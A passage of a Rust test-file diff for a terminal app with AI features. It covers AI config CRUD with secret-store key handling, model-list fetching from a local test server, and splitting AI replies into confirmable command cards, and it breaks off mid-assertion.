@@ -28,6 +28,61 @@ fn probe_reports_failure_for_unlistened_local_port() {
     }
 }
 
+/// 测试连接判定：慢速滴流增量（10ms 一条、总量远超预算）在墙钟截止处
+/// 报超时，而非被逐事件续期挂到通道关闭误判「测试通道意外关闭」（小预算
+/// 注入，不等真实 90s）。
+#[test]
+fn connection_verdict_times_out_on_slow_trickle() {
+    let (tx, rx) = flume::unbounded();
+    let sender = std::thread::spawn(move || {
+        for _ in 0..30 {
+            std::thread::sleep(std::time::Duration::from_millis(10));
+            if tx
+                .send(laterterm_ai::AiStreamEvent::Delta { text: "x".into() })
+                .is_err()
+            {
+                break;
+            }
+        }
+    });
+    let budget = std::time::Duration::from_millis(50);
+    let started = std::time::Instant::now();
+    let verdict = crate::workspace::WorkspaceView::await_connection_verdict(rx, budget);
+    assert!(started.elapsed() >= budget, "应在墙钟截止后才定态");
+    match verdict {
+        Err(message) => {
+            assert!(
+                message.contains("测试超时"),
+                "应为超时判定，实际：{message}"
+            )
+        }
+        Ok(()) => panic!("慢速滴流超预算应判超时"),
+    }
+    let _ = sender.join();
+}
+
+/// 测试连接判定：预算内收到 Done → Ok（正常路径不被墙钟误杀）。
+#[test]
+fn connection_verdict_returns_ok_on_done_within_budget() {
+    let (tx, rx) = flume::unbounded();
+    tx.send(laterterm_ai::AiStreamEvent::Delta { text: "x".into() })
+        .unwrap();
+    tx.send(laterterm_ai::AiStreamEvent::Done {
+        stop_reason: None,
+        usage: None,
+        tool_calls: Vec::new(),
+    })
+    .unwrap();
+    drop(tx);
+    assert!(
+        crate::workspace::WorkspaceView::await_connection_verdict(
+            rx,
+            std::time::Duration::from_secs(1)
+        )
+        .is_ok()
+    );
+}
+
 #[test]
 fn tab_status_transitions_are_idempotent() {
     let mut status = TabStatus::Running;
@@ -1096,4 +1151,2681 @@ fn totp_bar_ratio_smoothsteps_within_each_second() {
     );
     // 纪元起点本身 = 周期起点 = 满条
     assert_eq!(totp_bar_ratio(period, at(0)), 1.0);
+}
+
+// ───────── AI 配置 CRUD 与密钥环联动（设置面板「AI」分区） ─────────
+
+mod ai_settings {
+    use crate::workspace::WorkspaceView;
+    use gpui::TestAppContext;
+    use laterterm_secrets::{FileStore, SecretStore, ai_account};
+    use std::path::PathBuf;
+    use std::sync::Arc;
+
+    /// 构造前注入默认 StartupSettings（webdav_merge_chain 同款：测试直连构造
+    /// 会回退读真实 ~/.config/laterterm/settings.toml，本机残留令默认值断言
+    /// 机器态假红）。
+    fn inject_default_startup_settings(cx: &mut TestAppContext) {
+        cx.set_global(crate::StartupSettings(laterterm_config::Settings::default()));
+    }
+
+    /// 临时目录（进程号隔离；断言完成后整体清理）。
+    fn temp_dir(name: &str) -> PathBuf {
+        let dir = std::env::temp_dir().join(format!(
+            "laterterm-workspace-ai-test-{name}-{}",
+            std::process::id()
+        ));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        dir
+    }
+
+    /// 测试前置：注入落盘路径与 FileStore 密钥环（临时目录 secrets.json），
+    /// 打开「新建 AI 配置」弹窗并回填名称/模型/Key 三框。
+    fn seed_new_config_dialog(
+        workspace: &gpui::Entity<WorkspaceView>,
+        cx: &mut gpui::VisualTestContext,
+        dir: &std::path::Path,
+        store: &Arc<FileStore>,
+        name: &str,
+        model: &str,
+        key: &str,
+    ) {
+        workspace.update_in(cx, |view, _window, _cx| {
+            view.test_set_settings_save_path(dir.join("settings.toml"));
+            view.test_set_secret_store(store.clone());
+        });
+        workspace.update_in(cx, |view, window, cx| {
+            view.test_begin_ai_edit(None, window, cx);
+        });
+        workspace.update(cx, |view, cx| {
+            for (label, value) in [("名称", name), ("默认模型", model), ("API Key", key)] {
+                let (_, field) = view
+                    .test_ai_fields_mut()
+                    .iter()
+                    .find(|(field_name, _)| field_name == label)
+                    .unwrap()
+                    .clone();
+                field.update(cx, |field, cx| field.set_value(value, cx));
+            }
+            view.test_save_ai(cx);
+        });
+        cx.run_until_parked();
+    }
+
+    /// 新建保存的完整往返：元数据进内存并落盘（Key 绝不出现）、Key 进密钥环、
+    /// 输入框明文即弃、reload 后元数据原样读回。
+    #[gpui::test]
+    fn ai_save_persists_metadata_and_stores_key_in_secret_store(cx: &mut TestAppContext) {
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        let dir = temp_dir("crud");
+        let store = Arc::new(FileStore::new(dir.join("secrets.json")));
+        seed_new_config_dialog(
+            &workspace,
+            cx,
+            &dir,
+            &store,
+            "主力",
+            "gpt-4o-mini",
+            "sk-secret-42",
+        );
+        workspace.read_with(cx, |view, _| {
+            assert!(view.test_ai_error().is_none(), "保存应成功");
+            assert_eq!(view.test_settings().ai.len(), 1);
+            assert_eq!(view.test_settings().ai[0].name, "主力");
+            assert_eq!(view.test_settings().ai[0].model, "gpt-4o-mini");
+            assert!(view.test_settings().ai[0].enabled);
+            assert!(
+                view.test_ai_fields().is_empty(),
+                "保存成功后输入框明文即弃（ai_fields.clear 卫生口径）"
+            );
+        });
+        // 落盘：元数据在、Key 绝不进 settings.toml
+        let saved = std::fs::read_to_string(dir.join("settings.toml")).unwrap();
+        assert!(saved.contains("[[ai]]"), "{saved}");
+        assert!(
+            !saved.contains("sk-secret-42"),
+            "settings.toml 泄漏 Key：{saved}"
+        );
+        // 密钥环命中（注入的 FileStore = 临时目录 secrets.json）
+        assert_eq!(
+            store.get(&ai_account("主力").unwrap()).unwrap().as_deref(),
+            Some("sk-secret-42")
+        );
+        // 往返：reload 后元数据原样读回（save→load 无损，sanitize 幂等）
+        workspace.update(cx, |view, cx| view.test_reload_from_disk(cx));
+        workspace.read_with(cx, |view, _| {
+            assert_eq!(view.test_settings().ai.len(), 1);
+            assert_eq!(view.test_settings().ai[0].name, "主力");
+            assert_eq!(view.test_settings().ai[0].max_output_tokens, 4096);
+        });
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+        std::fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// 编辑改名 + Key 框留空：旧账户密钥迁移到新账户（save_totp 6827-6843
+    /// 同款），旧账户清空。
+    #[gpui::test]
+    fn ai_rename_migrates_key_between_secret_accounts(cx: &mut TestAppContext) {
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        let dir = temp_dir("rename");
+        let store = Arc::new(FileStore::new(dir.join("secrets.json")));
+        seed_new_config_dialog(
+            &workspace,
+            cx,
+            &dir,
+            &store,
+            "主力",
+            "gpt-4o-mini",
+            "sk-secret-42",
+        );
+        // 编辑改名：只改名称框，Key 框保持留空 = 迁移
+        workspace.update_in(cx, |view, window, cx| {
+            let entry = view.test_settings().ai[0].clone();
+            view.test_begin_ai_edit(Some(&entry), window, cx);
+        });
+        workspace.update(cx, |view, cx| {
+            assert!(
+                view.test_ai_fields()
+                    .iter()
+                    .any(|(name, _)| name == "API Key"),
+                "编辑弹窗应有 Key 框"
+            );
+            let (_, field) = view
+                .test_ai_fields_mut()
+                .iter()
+                .find(|(name, _)| name == "名称")
+                .unwrap()
+                .clone();
+            field.update(cx, |field, cx| field.set_value("备份", cx));
+            view.test_save_ai(cx);
+        });
+        cx.run_until_parked();
+        workspace.read_with(cx, |view, _| {
+            assert!(view.test_ai_error().is_none());
+            assert_eq!(view.test_settings().ai.len(), 1);
+            assert_eq!(view.test_settings().ai[0].name, "备份");
+        });
+        // 旧账户已清空，密钥在新账户
+        assert_eq!(store.get(&ai_account("主力").unwrap()).unwrap(), None);
+        assert_eq!(
+            store.get(&ai_account("备份").unwrap()).unwrap().as_deref(),
+            Some("sk-secret-42")
+        );
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+        std::fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// 编辑改名 + 重输 Key：新账户写新 Key、旧账户清空（评审修复路径：
+    /// 否则 settings.remove_ai 只删元数据，密钥环残留孤儿凭据）。
+    #[gpui::test]
+    fn ai_rename_with_new_key_covers_new_and_clears_old(cx: &mut TestAppContext) {
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        let dir = temp_dir("rename-rekey");
+        let store = Arc::new(FileStore::new(dir.join("secrets.json")));
+        seed_new_config_dialog(
+            &workspace,
+            cx,
+            &dir,
+            &store,
+            "主力",
+            "gpt-4o-mini",
+            "sk-secret-42",
+        );
+        // 编辑：改名 + 重输新 Key
+        workspace.update_in(cx, |view, window, cx| {
+            let entry = view.test_settings().ai[0].clone();
+            view.test_begin_ai_edit(Some(&entry), window, cx);
+        });
+        workspace.update(cx, |view, cx| {
+            for (label, value) in [("名称", "备份"), ("API Key", "sk-new-9")] {
+                let (_, field) = view
+                    .test_ai_fields_mut()
+                    .iter()
+                    .find(|(name, _)| name == label)
+                    .unwrap()
+                    .clone();
+                field.update(cx, |field, cx| field.set_value(value, cx));
+            }
+            view.test_save_ai(cx);
+        });
+        cx.run_until_parked();
+        workspace.read_with(cx, |view, _| {
+            assert!(view.test_ai_error().is_none(), "保存应成功");
+            assert_eq!(view.test_settings().ai.len(), 1);
+            assert_eq!(view.test_settings().ai[0].name, "备份");
+        });
+        // 旧账户已清空，新账户为新 Key
+        assert_eq!(
+            store.get(&ai_account("主力").unwrap()).unwrap(),
+            None,
+            "改名校 Key 后旧账户不得残留孤儿凭据"
+        );
+        assert_eq!(
+            store.get(&ai_account("备份").unwrap()).unwrap().as_deref(),
+            Some("sk-new-9")
+        );
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+        std::fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// 手改出的非法旧名（含 '/'，载入期 sanitize 只 trim 不拒）：改名 + 重输
+    /// Key 仍能保存成功——旧账户名推不出（ai_account 拒 '/'），清理降级为
+    /// 跳过而非报错挡保存（评审第 2 项修复路径钉住）。
+    #[gpui::test]
+    fn ai_rename_from_invalid_old_name_still_saves(cx: &mut TestAppContext) {
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        let dir = temp_dir("rename-invalid-old");
+        let store = Arc::new(FileStore::new(dir.join("secrets.json")));
+        workspace.update_in(cx, |view, _window, _cx| {
+            view.test_set_settings_save_path(dir.join("settings.toml"));
+            view.test_set_secret_store(store.clone());
+            // 绕过保存路径直构条目，模拟手改文件（endpoint/model 补齐保
+            // 证改名后的 validate 通过）
+            view.test_settings_mut()
+                .ai
+                .push(laterterm_config::AiConfig {
+                    name: "a/b".into(),
+                    endpoint: "https://api.example.com/v1".into(),
+                    model: "gpt-4o-mini".into(),
+                    ..Default::default()
+                });
+        });
+        workspace.update_in(cx, |view, window, cx| {
+            let entry = view.test_settings().ai[0].clone();
+            view.test_begin_ai_edit(Some(&entry), window, cx);
+        });
+        workspace.update(cx, |view, cx| {
+            for (label, value) in [("名称", "修好"), ("API Key", "sk-fixed-1")] {
+                let (_, field) = view
+                    .test_ai_fields_mut()
+                    .iter()
+                    .find(|(name, _)| name == label)
+                    .unwrap()
+                    .clone();
+                field.update(cx, |field, cx| field.set_value(value, cx));
+            }
+            view.test_save_ai(cx);
+        });
+        cx.run_until_parked();
+        workspace.read_with(cx, |view, _| {
+            assert!(view.test_ai_error().is_none(), "非法旧名不得挡住修复性保存");
+            assert_eq!(view.test_settings().ai.len(), 1);
+            assert_eq!(view.test_settings().ai[0].name, "修好");
+        });
+        assert_eq!(
+            store.get(&ai_account("修好").unwrap()).unwrap().as_deref(),
+            Some("sk-fixed-1")
+        );
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+        std::fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// 删除两段确认 + 联动删密钥：首击仅置确认态（配置与密钥都不动），
+    /// 二击后配置出 settings 且密钥环账户清空、落盘文件同步。
+    #[gpui::test]
+    fn ai_delete_removes_entry_and_secret(cx: &mut TestAppContext) {
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        let dir = temp_dir("delete");
+        let store = Arc::new(FileStore::new(dir.join("secrets.json")));
+        seed_new_config_dialog(
+            &workspace,
+            cx,
+            &dir,
+            &store,
+            "主力",
+            "gpt-4o-mini",
+            "sk-secret-42",
+        );
+        // 首击 = 置确认，未删
+        workspace.update(cx, |view, cx| view.test_delete_ai("主力", cx));
+        workspace.read_with(cx, |view, _| {
+            assert_eq!(view.test_settings().ai.len(), 1, "首击只置确认态");
+        });
+        assert_eq!(
+            store.get(&ai_account("主力").unwrap()).unwrap().as_deref(),
+            Some("sk-secret-42"),
+            "首击不动密钥"
+        );
+        // 二击 = 执行：配置 + 密钥联动清除
+        workspace.update(cx, |view, cx| view.test_delete_ai("主力", cx));
+        cx.run_until_parked();
+        workspace.read_with(cx, |view, _| {
+            assert!(view.test_ai_error().is_none());
+            assert!(view.test_settings().ai.is_empty(), "条目应删除");
+        });
+        assert_eq!(
+            store.get(&ai_account("主力").unwrap()).unwrap(),
+            None,
+            "密钥环账户应联动删除"
+        );
+        let saved = std::fs::read_to_string(dir.join("settings.toml")).unwrap();
+        assert!(!saved.contains("[[ai]]"), "落盘文件同步删除：{saved}");
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+        std::fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// 重名拒绝：同名保存被就地报错挡下（弹窗保持打开、原条目不被覆盖）。
+    #[gpui::test]
+    fn ai_save_rejects_duplicate_name_without_touching_existing(cx: &mut TestAppContext) {
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        let dir = temp_dir("duplicate");
+        let store = Arc::new(FileStore::new(dir.join("secrets.json")));
+        seed_new_config_dialog(
+            &workspace,
+            cx,
+            &dir,
+            &store,
+            "主力",
+            "gpt-4o-mini",
+            "sk-secret-42",
+        );
+        // 再建一条同名：报错留弹窗，原条目不动
+        workspace.update_in(cx, |view, window, cx| {
+            view.test_begin_ai_edit(None, window, cx);
+        });
+        workspace.update(cx, |view, cx| {
+            for (label, value) in [("名称", "主力"), ("默认模型", "another-model")] {
+                let (_, field) = view
+                    .test_ai_fields_mut()
+                    .iter()
+                    .find(|(field_name, _)| field_name == label)
+                    .unwrap()
+                    .clone();
+                field.update(cx, |field, cx| field.set_value(value, cx));
+            }
+            view.test_save_ai(cx);
+        });
+        cx.run_until_parked();
+        workspace.read_with(cx, |view, _| {
+            assert_eq!(view.test_ai_error(), Some("已存在同名配置"));
+            assert_eq!(view.test_settings().ai.len(), 1);
+            assert_eq!(
+                view.test_settings().ai[0].model,
+                "gpt-4o-mini",
+                "原条目不被覆盖"
+            );
+            assert!(!view.test_ai_fields().is_empty(), "保存失败弹窗应保持打开");
+        });
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+        std::fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// 载入期 sanitize（reload 路径）：名称 trim、保留头名自定义头剔除、
+    /// 空名条目整条丢弃——手改的「带病配置」不活到请求期。
+    #[gpui::test]
+    fn ai_entries_sanitize_on_reload(cx: &mut TestAppContext) {
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        let dir = temp_dir("sanitize");
+        let settings_path = dir.join("settings.toml");
+        std::fs::write(
+            &settings_path,
+            "[[ai]]\nname = \"  主力  \"\nmodel = \"m\"\ncustom_headers = [[\"Authorization\", \"hijack\"], [\"X-Ok\", \"v\"]]\n\n[[ai]]\nmodel = \"ghost\"\n",
+        )
+        .unwrap();
+        workspace.update_in(cx, |view, _window, _cx| {
+            view.test_set_settings_save_path(settings_path.clone());
+        });
+        workspace.update(cx, |view, cx| view.test_reload_from_disk(cx));
+        workspace.read_with(cx, |view, _| {
+            let ai = &view.test_settings().ai;
+            assert_eq!(ai.len(), 1, "空名条目应整条丢弃");
+            assert_eq!(ai[0].name, "主力", "名称应 trim");
+            assert_eq!(
+                ai[0].custom_headers,
+                vec![("X-Ok".to_string(), "v".to_string())],
+                "保留头名自定义头应剔除"
+            );
+            assert!(view.test_ai_error().is_none());
+        });
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+        std::fs::remove_dir_all(&dir).unwrap();
+    }
+}
+
+// ───────── 模型列表拉取（设置弹窗「拉取模型列表」） ─────────
+
+mod ai_models {
+    use crate::workspace::WorkspaceView;
+    use gpui::TestAppContext;
+    use laterterm_secrets::FileStore;
+    use std::path::PathBuf;
+    use std::sync::Arc;
+
+    /// 构造前注入默认 StartupSettings（ai_settings 模块同款：防本机残留
+    /// settings.toml 令断言机器态假红）。
+    fn inject_default_startup_settings(cx: &mut TestAppContext) {
+        cx.set_global(crate::StartupSettings(laterterm_config::Settings::default()));
+    }
+
+    /// 临时目录（进程号隔离；断言完成后整体清理）。
+    fn temp_dir(name: &str) -> PathBuf {
+        let dir = std::env::temp_dir().join(format!(
+            "laterterm-workspace-ai-models-test-{name}-{}",
+            std::process::id()
+        ));
+        let _ = std::fs::remove_dir_all(&dir);
+        std::fs::create_dir_all(&dir).unwrap();
+        dir
+    }
+
+    /// /models 200：官方 OpenAI 形（第二条带 display_name，覆盖展示拼接）。
+    const MODELS_RESPONSE: &[u8] = concat!(
+        "HTTP/1.1 200 OK\r\ncontent-type: application/json\r\nconnection: close\r\n\r\n",
+        "{\"object\":\"list\",\"data\":[{\"id\":\"gpt-4o-mini\"},",
+        "{\"id\":\"gpt-4o\",\"display_name\":\"GPT-4o\"}]}",
+    )
+    .as_bytes();
+
+    /// 只应答一次的本地 HTTP 服务（laterterm-ai 测试 serve_once 同款简化形，
+    /// GET 无体：读掉请求头即回写预置应答）。返回端点基址。
+    fn serve_models_once(response: &'static [u8]) -> String {
+        let listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let address = listener.local_addr().unwrap();
+        std::thread::spawn(move || {
+            let (mut stream, _) = listener.accept().unwrap();
+            let mut buffer = [0u8; 4096];
+            loop {
+                match std::io::Read::read(&mut stream, &mut buffer) {
+                    Ok(0) | Err(_) => break,
+                    Ok(read) => {
+                        if buffer[..read]
+                            .windows(4)
+                            .any(|window| window == b"\r\n\r\n")
+                        {
+                            break;
+                        }
+                    }
+                }
+            }
+            use std::io::Write;
+            let _ = stream.write_all(response);
+            let _ = stream.flush();
+            // drop 关流：对端读到 EOF
+        });
+        format!("http://{address}")
+    }
+
+    /// 测试前置：注入落盘路径与 FileStore 密钥环，打开「新建 AI 配置」弹窗
+    /// 并回填名称/BaseUrl 两框（提供商默认 OpenAI 兼容）。
+    fn seed_open_dialog(
+        workspace: &gpui::Entity<WorkspaceView>,
+        cx: &mut gpui::VisualTestContext,
+        dir: &std::path::Path,
+        store: &Arc<FileStore>,
+        endpoint: &str,
+    ) {
+        workspace.update_in(cx, |view, _window, _cx| {
+            view.test_set_settings_save_path(dir.join("settings.toml"));
+            view.test_set_secret_store(store.clone());
+        });
+        workspace.update_in(cx, |view, window, cx| {
+            view.test_begin_ai_edit(None, window, cx);
+        });
+        workspace.update(cx, |view, cx| {
+            for (label, value) in [
+                ("名称", "本地"),
+                ("BaseUrl", endpoint),
+                ("API Key", "test-key"),
+            ] {
+                let (_, field) = view
+                    .test_ai_fields_mut()
+                    .iter()
+                    .find(|(field_name, _)| field_name == label)
+                    .unwrap()
+                    .clone();
+                field.update(cx, |field, cx| field.set_value(value, cx));
+            }
+        });
+    }
+
+    /// 拉取端到端：本地回环 /models → 候选回填 + anchored 下拉展开 → 关弹窗
+    /// 清态（列表是内存态，弹窗关闭即弃——硬要求 1）。
+    #[gpui::test]
+    fn ai_models_fetch_fills_candidates_and_dismiss_clears(cx: &mut TestAppContext) {
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        let dir = temp_dir("fetch");
+        let store = Arc::new(FileStore::new(dir.join("secrets.json")));
+        let endpoint = serve_models_once(MODELS_RESPONSE);
+        seed_open_dialog(&workspace, cx, &dir, &store, &endpoint);
+        let anchor = gpui::Point {
+            x: gpui::px(12.0),
+            y: gpui::px(34.0),
+        };
+        workspace.update(cx, |view, cx| {
+            view.test_fetch_ai_models(anchor, cx);
+            assert!(view.test_ai_models_fetching(), "点击后应进入在途态");
+        });
+        cx.run_until_parked();
+        workspace.read_with(cx, |view, _| {
+            assert!(!view.test_ai_models_fetching(), "回写后应复位在途态");
+            let ids: Vec<&str> = view
+                .test_ai_model_candidates()
+                .iter()
+                .map(|model| model.id.as_str())
+                .collect();
+            assert_eq!(ids, vec!["gpt-4o-mini", "gpt-4o"], "候选应保序回填");
+            assert!(
+                view.test_ai_model_dropdown_open().is_some(),
+                "成功后应在触发点展开候选下拉"
+            );
+            assert!(view.test_ai_error().is_none());
+        });
+        // 清态：关弹窗即弃（不落盘）
+        workspace.update_in(cx, |view, window, cx| {
+            view.test_dismiss_ai(window, cx);
+        });
+        workspace.read_with(cx, |view, _| {
+            assert!(
+                view.test_ai_model_candidates().is_empty(),
+                "关弹窗应即弃候选"
+            );
+            assert!(
+                view.test_ai_model_dropdown_open().is_none(),
+                "关弹窗应收起下拉"
+            );
+        });
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+        std::fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// 「拉取模型列表」钮显示门（硬要求 1）：Unknown 提供商不渲染；防御门
+    /// 让 Unknown 下的拉取调用静默退出——不进在途、不出候选。
+    #[gpui::test]
+    fn ai_models_button_hidden_and_fetch_rejected_for_unknown_provider(cx: &mut TestAppContext) {
+        use laterterm_config::AiProvider;
+        assert!(!WorkspaceView::test_ai_models_button_visible(
+            AiProvider::Unknown
+        ));
+        assert!(WorkspaceView::test_ai_models_button_visible(
+            AiProvider::OpenAiCompatible
+        ));
+        assert!(WorkspaceView::test_ai_models_button_visible(
+            AiProvider::Anthropic
+        ));
+
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        let dir = temp_dir("unknown");
+        let store = Arc::new(FileStore::new(dir.join("secrets.json")));
+        // 假端点不监听任何端口：防御门若失效，请求会挂在连接失败/超时上，
+        // 在途态与候选断言即可分辨
+        seed_open_dialog(&workspace, cx, &dir, &store, "http://127.0.0.1:9");
+        workspace.update(cx, |view, cx| {
+            view.test_force_ai_provider_unknown();
+            view.test_fetch_ai_models(
+                gpui::Point {
+                    x: gpui::px(0.0),
+                    y: gpui::px(0.0),
+                },
+                cx,
+            );
+            assert!(!view.test_ai_models_fetching(), "Unknown 不应进入在途态");
+            assert!(view.test_ai_model_candidates().is_empty());
+        });
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+        std::fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// 下拉点选：把模型 id 写回「默认模型」输入框并收起浮层（display 仅
+    /// 展示，回填只取 id；拉取链路已由上一测覆盖，此处预置候选钉点选）。
+    #[gpui::test]
+    fn ai_models_pick_writes_back_default_model_field(cx: &mut TestAppContext) {
+        inject_default_startup_settings(cx);
+        let (workspace, cx) = cx.add_window_view(WorkspaceView::new);
+        let dir = temp_dir("pick");
+        let store = Arc::new(FileStore::new(dir.join("secrets.json")));
+        seed_open_dialog(&workspace, cx, &dir, &store, "https://relay.example.com/v1");
+        workspace.update(cx, |view, cx| {
+            *view.test_ai_model_candidates_mut() = vec![
+                laterterm_ai::AiModelInfo {
+                    id: "gpt-4o-mini".into(),
+                    display: None,
+                },
+                laterterm_ai::AiModelInfo {
+                    id: "claude-sonnet".into(),
+                    display: Some("Claude Sonnet".into()),
+                },
+            ];
+            view.test_select_ai_model("claude-sonnet", cx);
+            let (_, field) = view
+                .test_ai_fields()
+                .iter()
+                .find(|(field_name, _)| field_name == "默认模型")
+                .unwrap()
+                .clone();
+            assert_eq!(
+                field.read(cx).value(),
+                "claude-sonnet",
+                "点选应把 id 写回「默认模型」输入框"
+            );
+        });
+        workspace.read_with(cx, |view, _| {
+            assert!(
+                view.test_ai_model_dropdown_open().is_none(),
+                "点选应收起下拉"
+            );
+        });
+        workspace.read_with(cx, |view, _| view.test_close_sessions());
+        std::fs::remove_dir_all(&dir).unwrap();
+    }
+}
+
+/// 自定义头文本域解析：首个冒号切分（值内冒号保留）、逐段 trim、
+/// 空行/无冒号行/空名行跳过。
+#[test]
+fn custom_headers_text_parsing_splits_on_first_colon() {
+    use crate::workspace::parse_custom_headers_text;
+    assert_eq!(
+        parse_custom_headers_text("X-Team-Route: cn-north\nX-Trace: a:b\n"),
+        vec![
+            ("X-Team-Route".to_string(), "cn-north".to_string()),
+            ("X-Trace".to_string(), "a:b".to_string()),
+        ],
+        "首个冒号切分，值内冒号保留"
+    );
+    assert_eq!(
+        parse_custom_headers_text("  X-Trim :  v  "),
+        vec![("X-Trim".to_string(), "v".to_string())],
+        "名值两侧空白收边"
+    );
+    assert!(
+        parse_custom_headers_text("\n  \nno-colon\n: empty-name\n").is_empty(),
+        "空行/无冒号行/空名行跳过"
+    );
+}
+
+// ───────── AI 命令执行闭环（围栏切分 / 两段确认 / 目标推导，设计 §5.4/§6） ─────────
+
+mod ai_cmd_execution {
+    use crate::workspace::{
+        AiCommand, AiCommandRun, AiContextBlock, AiContextKind, AiMessage, AiTextSegment, PaneId,
+        WorkspaceView, default_cmd_target, extract_commands, split_fenced_segments,
+    };
+    use gpui::TestAppContext;
+
+    // —— 围栏切分纯函数（§5.4 提取段） ——
+
+    /// 文本段与命令段交错有序、语言标记忽略；extract_commands 是段序的
+    /// 命令投影（渲染分段与提取同源，第 i 个命令段 ↔ 第 i 张卡）。
+    #[test]
+    fn fence_split_produces_text_and_command_segments_in_order() {
+        let text = "先看这个：\n```bash\necho hi\n```\n再试：\n```\nls -la\n```";
+        assert_eq!(
+            split_fenced_segments(text),
+            vec![
+                AiTextSegment::Text("先看这个：".into()),
+                AiTextSegment::Command("echo hi".into()),
+                AiTextSegment::Text("再试：".into()),
+                AiTextSegment::Command("ls -la".into()),
+            ],
+            "{text}"
+        );
+        assert_eq!(
+            extract_commands(text),
+            vec!["echo hi".to_string(), "ls -la".to_string()]
+        );
+    }
+
+    /// 评审修订项 1 硬防线：多命令同块按行拆卡（一次弹窗一条命令不因模型
+    /// 违约而失守）；空行跳过、命令行 trim 收边（显示与发送同串）。
+    #[test]
+    fn fence_split_breaks_multi_line_block_into_one_card_per_line() {
+        let text = "```\n  docker ps  \n\n  docker rm x  \n```";
+        assert_eq!(
+            extract_commands(text),
+            vec!["docker ps".to_string(), "docker rm x".to_string()],
+            "多行围栏拆行分卡，空行跳过，两侧空白收边"
+        );
+    }
+
+    /// 未闭合围栏（停止/流中断）：整段按纯文本保留（含开栏标记，与流式期
+    /// 所见一致），绝不产出可执行卡。
+    #[test]
+    fn fence_split_keeps_unclosed_fence_as_plain_text() {
+        let text = "可以这样：\n```bash\ncurl example.incomplete";
+        let segments = split_fenced_segments(text);
+        assert!(
+            segments
+                .iter()
+                .all(|segment| matches!(segment, AiTextSegment::Text(_))),
+            "未闭合围栏不得出现命令段: {segments:?}"
+        );
+        assert_eq!(extract_commands(text), Vec::<String>::new());
+        let joined = match &segments[1] {
+            AiTextSegment::Text(text) => text.clone(),
+            other => panic!("应为文本段: {other:?}"),
+        };
+        assert!(joined.contains("```bash"), "开栏标记保留: {joined}");
+        assert!(joined.contains("curl example.incomplete"));
+    }
+
+    /// 缩进的标记行同样开/关栏（trim_start 判定）；无围栏纯文本整段原样。
+    #[test]
+    fn fence_split_toggles_on_indented_marker_and_passes_plain_text() {
+        assert_eq!(
+            split_fenced_segments("  ```\nls\n  ```"),
+            vec![AiTextSegment::Command("ls".into())],
+            "缩进标记行照常开/关栏"
+        );
+        assert_eq!(
+            split_fenced_segments("没有围栏的一行"),
+            vec![AiTextSegment::Text("没有围栏的一行".into())]
+        );
+        assert!(extract_commands("没有围栏").is_empty());
+    }
+
+    // —— 默认目标推导（§5.4：附加块 pane_id 回指 > 焦点窗格 > 首个 Running） ——
+
+    fn user_with_attachments(pane_ids: &[u64]) -> AiMessage {
+        AiMessage::User {
+            text: "问题".into(),
+            attachments: pane_ids
+                .iter()
+                .map(|&id| AiContextBlock {
+                    kind: AiContextKind::Terminal {
+                        pane_id: PaneId(id),
+                    },
+                    title: "标题仅展示".into(),
+                    text: "上下文".into(),
+                    truncated: false,
+                })
+                .collect(),
+        }
+    }
+
+    /// 只挂了文件块的消息：文件块没有窗格可回指，不参与目标推导——
+    /// 全文件块的消息视同「附加块全灭」，走焦点 > 首个 Running 回退。
+    #[test]
+    fn default_target_skips_file_blocks() {
+        let file_block = || AiContextBlock {
+            kind: AiContextKind::File {
+                path: std::path::PathBuf::from("/tmp/a.log"),
+            },
+            title: "a.log".into(),
+            text: "内容".into(),
+            truncated: false,
+        };
+        let running = |id: PaneId| id == PaneId(1) || id == PaneId(3);
+        // 只有文件块 → 跳过回指层，落焦点窗格
+        let files_only = vec![
+            AiMessage::User {
+                text: "问题".into(),
+                attachments: vec![file_block()],
+            },
+            assistant(),
+        ];
+        assert_eq!(
+            default_cmd_target(
+                &files_only,
+                1,
+                running,
+                Some(PaneId(1)),
+                &[PaneId(1), PaneId(3)]
+            ),
+            Some(PaneId(1)),
+            "文件块不参与回指，回退焦点窗格"
+        );
+        // 混合块：同一消息里终端块仍照常回指（退出块与文件块都跳过）
+        let mixed = vec![
+            AiMessage::User {
+                text: "问题".into(),
+                attachments: vec![
+                    AiContextBlock {
+                        kind: AiContextKind::Terminal { pane_id: PaneId(9) },
+                        title: "已退出".into(),
+                        text: "内容".into(),
+                        truncated: false,
+                    },
+                    file_block(),
+                    AiContextBlock {
+                        kind: AiContextKind::Terminal { pane_id: PaneId(3) },
+                        title: "存活".into(),
+                        text: "内容".into(),
+                        truncated: false,
+                    },
+                ],
+            },
+            assistant(),
+        ];
+        assert_eq!(
